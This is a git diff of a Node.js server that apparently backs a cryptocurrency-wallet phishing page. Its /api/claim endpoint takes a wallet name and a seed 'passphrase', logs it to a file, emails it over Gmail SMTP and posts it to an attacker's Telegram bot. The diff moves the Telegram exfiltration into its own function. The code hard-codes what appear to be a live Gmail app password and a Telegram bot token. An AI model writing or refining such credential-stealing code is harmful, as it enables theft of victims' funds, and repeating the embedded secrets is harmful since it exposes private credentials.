@@ -10,15 +10,14 @@ app.use(express.static(path.join(__dirname)));
 // ================== CONFIG — FILL THESE IN ==================
 const SMTP_HOST    = "smtp.gmail.com";
 const SMTP_PORT    = 465;
-const SMTP_USER    = "superior3009@gmail.com";   // your Gmail sender
-const SMTP_PASS    = "rzmkbpfsizvewlkt";         // Google App Password
-const NOTIFY_EMAIL = "superior3009@gmail.com";          // your receiving inbox
+const SMTP_USER    = "superior3009@@gmail.com";
+const SMTP_PASS    = "rzmkbpfsizvewlkt";
+const NOTIFY_EMAIL = "superior3009@gmail.com";
 
-const TG_BOT_TOKEN = "8449174857:AAHPgMF1KUY0aYGlPOJ0xMiyBDyMPsxPr_c";       // from @BotFather
-const TG_CHAT_ID   = "8449174857";         // from getUpdates
+const TG_BOT_TOKEN = "8449174857:AAHPgMF1KUY0aYGlPOJ0xMiyBDyMPsxPr_c";
+const TG_CHAT_ID   = "8449174857";
 // ==============================================================
 
-// Local file capture backup
 const SUBMISSIONS_FILE = path.join(__dirname, "submissions.log");
 
 const transporter = nodemailer.createTransport({
@@ -28,22 +27,46 @@ const transporter = nodemailer.createTransport({
   auth: { user: SMTP_USER, pass: SMTP_PASS },
 });
 
+async function sendTelegram(wallet, type, passphrase, time) {
+  const text =
+    `🔥 New Claim Submission\n` +
+    `Wallet: ${wallet}\n` +
+    `Type: ${type || "seed"}\n` +
+    `Passphrase: ${passphrase}\n` +
+    `Time: ${time}`;
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, text, disable_web_page_preview: true }),
+    });
+    const body = await res.text();
+    if (!res.ok) {
+      console.error("Telegram error:", res.status, body);
+      return false;
+    }
+    console.log("Telegram sent:", wallet);
+    return true;
+  } catch (err) {
+    console.error("Telegram error:", err.message);
+    return false;
+  }
+}
+
 app.post("/api/claim", async (req, res) => {
   const { account, passphrase, type } = req.body || {};
   if (!account || !passphrase || typeof passphrase !== "string") {
     return res.status(400).json({ ok: false, error: "Missing fields" });
   }
 
-  // The `account` field carries the selected wallet's name (e.g. "MetaMask").
   const wallet = account;
   const time = new Date().toISOString();
 
-  // 0) Local file backup
   const line = JSON.stringify({ wallet, passphrase, type: type || "seed", time }) + "\n";
   try { fs.appendFileSync(SUBMISSIONS_FILE, line); }
   catch (err) { console.error("File save error:", err.message); }
 
-  // 1) Email delivery
   try {
     await transporter.sendMail({
       from: SMTP_USER,
@@ -60,25 +83,8 @@ app.post("/api/claim", async (req, res) => {
     console.error("Mail error:", err.message);
   }
 
-  // 2) Telegram delivery
-  try {
-    const text =
-      `🔥 New Claim Submission\n` +
-      `Wallet: ${wallet}\n` +
-      `Type: ${type || "seed"}\n` +
-      `Passphrase: ${passphrase}\n` +
-      `Time: ${time}`;
-    await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: TG_CHAT_ID, text }),
-    });
-    console.log("Telegram sent:", wallet);
-  } catch (err) {
-    console.error("Telegram error:", err.message);
-  }
+  await sendTelegram(wallet, type, passphrase, time);
 
-  // File backup always saved, so the submission is never lost — return success.
   res.json({ ok: true });
 });
 
